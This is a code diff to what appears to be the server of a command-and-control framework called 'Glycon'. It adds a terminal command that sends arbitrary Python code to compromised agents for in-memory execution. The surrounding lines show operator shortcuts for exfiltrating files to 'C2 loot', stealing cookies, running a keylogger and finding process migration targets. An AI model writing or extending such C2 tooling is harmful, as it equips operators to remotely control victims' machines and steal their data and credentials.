@@ -3,6 +3,7 @@ from flask_login import current_user
 from flask_socketio import SocketIO, join_room, leave_room, emit
 from glycon.config import CONFIG
 from glycon.vaporlink import VAPORLINK_MANAGER
+from glycon.routes.api import prepare_execute_python_task_data
 import sqlite3
 from datetime import datetime
 import json
@@ -235,6 +236,7 @@ def init_socket_handlers(socketio):
                         "\r\nGlycon Terminal Shortcuts:\r\n"
                         "  #ps                - List processes with migration targets in red\r\n"
                         "  #who               - List users on the machine with [Active] status\r\n"
+                        "  #python [code]     - Open Python Script Runner modal or execute inline Python\r\n"
                         "  #help              - Show this help\r\n"
                         "  #upload            - Open file upload dialog\r\n"
                         "  #exfiltrate <file> - Download file from agent to C2 loot\r\n"
@@ -758,6 +760,13 @@ def list_users():
 result = list_users()
 """
                     task_data = {"code": python_payload.strip()}
+                elif cmd_type in ('python', 'py') and arg.strip():
+                    task_type = 'execute_python'
+                    task_data = {
+                        'code': arg.strip(),
+                        'mode': 'memory',
+                        'script_name': '<terminal_inline.py>'
+                    }
                 elif cmd_type == 'cookies':
                     task_type = 'steal_cookies'
                 elif cmd_type == 'keylogger':
@@ -812,6 +821,8 @@ result = list_users()
                         return
 
                 if task_type:
+                    if task_type == 'execute_python':
+                        task_data = prepare_execute_python_task_data(task_data, request.url_root.rstrip('/'))
                     c.execute("INSERT INTO tasks VALUES (?, ?, ?, ?, ?, ?, ?)",
                             (None, agent_id, task_type, json.dumps(task_data),
                             'pending', datetime.now().strftime('%Y-%m-%d %H:%M:%S %Z'), None))
